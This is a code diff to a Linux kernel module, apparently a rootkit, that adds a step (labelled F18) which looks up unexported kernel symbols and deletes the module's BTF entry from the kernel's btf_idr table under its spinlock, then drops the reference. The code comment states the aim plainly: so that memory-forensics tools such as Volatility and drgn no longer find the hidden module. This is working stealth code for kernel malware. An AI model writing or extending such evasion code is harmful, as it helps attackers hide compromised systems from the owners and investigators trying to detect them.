@@ -30,6 +30,10 @@ static void __remove_btf_sysfs(struct module *mod)
     static struct list_head *(*btf_modules_fn)(void) = NULL;
     static struct kobject *(*btf_kobj_fn)(void) = NULL;
     static u32 (*fn_btf_obj_id)(const struct btf *) = NULL;
+    static void (*fn_idr_remove)(struct idr *, unsigned long) = NULL;
+    static void (*fn_btf_put)(struct btf *) = NULL;
+    static struct idr *p_btf_idr = NULL;
+    static spinlock_t *p_btf_idr_lock = NULL;
     struct list_head *head, *pos;
     struct kobject *kobj;
 
@@ -62,6 +66,28 @@ static void __remove_btf_sysfs(struct module *mod)
             /* Capture BTF id before sysfs removal for F7 filtering */
             if (fn_btf_obj_id && *btp)
                 WRITE_ONCE(nch_hidden_btf_id, fn_btf_obj_id(*btp));
+            /* F18: purge entry from btf_idr so Volatility/drgn walking
+             * the kernel IDR directly no longer finds this module's BTF.
+             * Hold btf_idr_lock (spinlock) across the removal as the
+             * kernel does in btf_free() to avoid a concurrent reader race. */
+            if (!fn_idr_remove)
+                fn_idr_remove = (void (*)(struct idr *, unsigned long))
+                                    resolve_sym("idr_remove");
+            if (!p_btf_idr)
+                p_btf_idr = (struct idr *)resolve_sym("btf_idr");
+            if (!p_btf_idr_lock)
+                p_btf_idr_lock = (spinlock_t *)resolve_sym("btf_idr_lock");
+            if (fn_idr_remove && p_btf_idr && nch_hidden_btf_id) {
+                if (p_btf_idr_lock) spin_lock(p_btf_idr_lock);
+                fn_idr_remove(p_btf_idr, nch_hidden_btf_id);
+                if (p_btf_idr_lock) spin_unlock(p_btf_idr_lock);
+                /* btf_put() drops the ref held by the IDR, allowing the
+                 * btf object to be freed once all other refs drain. */
+                if (!fn_btf_put)
+                    fn_btf_put = (void (*)(struct btf *))resolve_sym("btf_put");
+                if (fn_btf_put && *btp)
+                    fn_btf_put(*btp);
+            }
             if (*bap)
                 sysfs_remove_bin_file(kobj, *bap);
             return;
